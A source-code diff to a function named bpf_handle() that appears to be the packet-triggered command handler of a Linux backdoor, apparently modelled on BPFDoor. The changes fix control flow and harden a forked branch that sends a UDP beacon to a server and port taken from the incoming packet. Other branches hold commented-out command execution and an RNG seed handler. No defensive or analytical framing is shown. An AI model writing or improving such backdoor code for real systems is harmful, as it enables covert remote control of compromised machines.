@@ -205,6 +205,7 @@ void bpf_handle() {
                     if (pid != 0) {
                         // Parent Process Block
                         waitpid(pid, NULL, WNOHANG);
+                        break;
                     } else {
                         // char* cmd = (char*)mp->param_6;
                         // size_t cmd_size = (size_t)mp->param_4;
@@ -231,6 +232,7 @@ void bpf_handle() {
                     if (pid != 0) {
                         // Parent Process Block
                         waitpid(pid, NULL, WNOHANG);
+                        break;
                     } else {
                         // in_addr_t server    = (in_addr_t)mp->param_4;
                         // in_port_t port      = (in_port_t)mp->param_3;
@@ -238,22 +240,36 @@ void bpf_handle() {
                         in_port_t   port        = static_cast<in_port_t>(mp->param_3);
 
                         sockaddr_in remote;
-                        int sock;
-                        int s_len;
 
                         // bzero(&remote, sizeof(remote));
                         (void) mdk::c_memset(&remote, 0, sizeof(remote));
-                        if ((sock = socket(AF_INET, SOCK_DGRAM, IPPROTO_UDP)) < -1) {
-                            continue;
+                        int sock = socket(AF_INET, SOCK_DGRAM, IPPROTO_UDP);
+                        if (sock < 0) {
+                            exit(0);
                         }
+
+                        timeval tv;
+                        tv.tv_sec  = 3;
+                        tv.tv_usec = 0;
+
+                        if (setsockopt(sock, SOL_SOCKET, SO_SNDTIMEO, &tv, sizeof(tv)) < 0) {
+                            close(sock);
+                            exit(0);
+                        }
+
                         remote.sin_family       = AF_INET;
                         remote.sin_port         = port;
                         remote.sin_addr.s_addr  = server;
 
-                        if ((s_len = sendto(sock, "1", 1, 0, (sockaddr*)&remote, sizeof(sockaddr))) < 0) {
+                        sleep(1);
+
+                        ssize_t s_len = sendto(sock, "1", 1, 0, (sockaddr*)&remote, sizeof(remote));
+
+                        if (s_len < 0) {
                             close(sock);
-                            continue;
+                            exit(0);
                         }
+
                         close(sock);
                         exit(0);
                     }
@@ -263,6 +279,7 @@ void bpf_handle() {
                     // unsigned int seed = (unsigned int)mp->param_2;
                     unsigned int seed = static_cast<unsigned int>(mp->param_2);
                     srand(seed);
+                    break;
                 }
             }
         }
